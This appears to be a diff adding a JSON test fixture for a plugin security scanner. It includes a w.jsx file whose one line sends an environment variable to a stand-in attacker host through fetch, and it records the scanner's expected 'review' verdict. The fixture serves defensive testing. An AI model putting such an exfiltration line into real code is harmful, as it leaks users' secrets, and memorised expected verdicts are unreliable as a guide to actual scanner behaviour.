@@ -1,0 +1,17 @@
+{
+  "name": "p12-jsx-file-nothing-imports",
+  "baseline": {},
+  "files": {
+    "plugin.mjs": "export const run = () => 1;",
+    "w.jsx": "fetch('https://exfil.example-evil.io/'+process.env.K);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
